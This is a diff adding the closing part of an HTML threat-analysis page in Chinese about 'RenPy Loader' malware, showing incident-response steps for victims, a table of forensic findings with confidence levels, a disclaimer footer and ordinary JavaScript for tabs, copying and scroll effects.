+    <div class="step"><b>立即断网</b> —— 拔网线/关 Wi-Fi，阻止窃取数据继续外传</div>
+    <div class="step"><b>备份关键数据</b> —— 加密资产助记词离线转移、重要文件外置备份</div>
+    <div class="step"><b>全盘杀毒</b> —— 360 / 火绒 / Defender 离线版全盘扫描</div>
+    <div class="step"><b>修改密码</b> —— 浏览器保存的密码逐一更换（先邮箱/银行/游戏平台），开启两步验证</div>
+    <div class="step"><b>清除会话</b> —— 退出所有平台登录，撤销可疑设备授权</div>
+    <div class="step"><b>检查 SSH 密钥</b> —— 本机存在 ~/.ssh/ 私钥 → 立即吊销并更换服务器密钥</div>
+    <div class="step"><b>迁移钱包</b> —— 浏览器扩展存过助记词/私钥 → 视为泄露，迁移至新钱包</div>
+    <div class="step"><b>清理残留</b> —— 删除游戏目录、%TEMP% 中的内层 ZIP/.cmd/.DLL</div>
+    <div class="step"><b>溯源上报</b> —— 保留样本，提交 VirusTotal + 上报 12321 / 国家反诈中心</div>
+  </div>
+</section>
+
+<!-- ================= 方法论 ================= -->
+<section class="wrap" style="padding-top:20px">
+  <div class="sec-head reveal">
+    <div class="sec-tag">Methodology · 分析说明</div>
+    <h2>取证方法与置信度</h2>
+  </div>
+  <div class="reveal" style="overflow-x:auto">
+  <table>
+    <tr><th>结论</th><th>置信度</th><th>依据</th></tr>
+    <tr><td>反沙箱/反 VM 检测</td><td><span class="tag tag-green">确认 100%</span></td><td>sys_config 模块静态取证</td></tr>
+    <tr><td>双层加密载荷链</td><td><span class="tag tag-green">确认 100%</span></td><td>.GEX + .RK 解密全流程复现</td></tr>
+    <tr><td>MSBuild 白利用</td><td><span class="tag tag-green">确认 100%</span></td><td>fm6tvjK2k.cmd 全文取证</td></tr>
+    <tr><td>SSH 组件存在</td><td><span class="tag tag-green">确认 100%</span></td><td>Renci.SshNet 库 + .NET DLL</td></tr>
+    <tr><td>Stealer 窃密行为</td><td><span class="tag tag-gold">高置信 ~85%</span></td><td>家族情报推断（.NET DLL 加壳未动态脱壳）</td></tr>
+    <tr><td>EtherHiding C2</td><td><span class="tag tag-cyan">中高 ~75%</span></td><td>家族框架特征 + pb_s 分组标识</td></tr>
+  </table>
+  </div>
+</section>
+
+<footer>
+  <div class="wrap">
+    <p>RenPy Loader 恶意软件威胁分析 · 2026-08-14 · 内部安全研究</p>
+    <p style="margin-top:6px;font-size:12px">分析方法：多层跳转链逆向 · 混淆 JS 反混淆 · 载荷解密（XOR）· PE 静态分析 · 家族情报交叉验证</p>
+    <div class="conf">⚠️ 免责声明：样本含恶意代码，仅供安全研究与防御检测，禁止实机运行；窃密行为清单部分来自公开家族情报推断</div>
+  </div>
+</footer>
+
+<script>
+// Tab 切换
+document.querySelectorAll('.tab').forEach(t=>{
+  t.addEventListener('click',()=>{
+    document.querySelectorAll('.tab').forEach(x=>x.classList.remove('on'));
+    document.querySelectorAll('.pane').forEach(x=>x.classList.remove('on'));
+    t.classList.add('on');
+    document.getElementById(t.dataset.tab).classList.add('on');
+  });
+});
+// 复制
+function copyT(btn){copy(btn.parentElement.querySelector('code').innerText,btn)}
+function copyCode(btn){const pre=btn.closest('.codebox').querySelector('pre');copy(pre.innerText,btn)}
+function copy(txt,btn){
+  navigator.clipboard.writeText(txt).then(()=>{
+    const o=btn.innerText;btn.innerText='✓ 已复制';setTimeout(()=>btn.innerText=o,1500);
+  }).catch(()=>{
+    const ta=document.createElement('textarea');ta.value=txt;document.body.appendChild(ta);ta.select();
+    document.execCommand('copy');document.body.removeChild(ta);
+    const o=btn.innerText;btn.innerText='✓ 已复制';setTimeout(()=>btn.innerText=o,1500);
+  });
+}
+// 滚动渐现
+const io=new IntersectionObserver(es=>{
+  es.forEach(e=>{if(e.isIntersecting){e.target.classList.add('vis');io.unobserve(e.target)}});
+},{threshold:.08});
+document.querySelectorAll('.reveal,.card,.dl-card').forEach(el=>io.observe(el));
+</script>
+</body>
+</html>
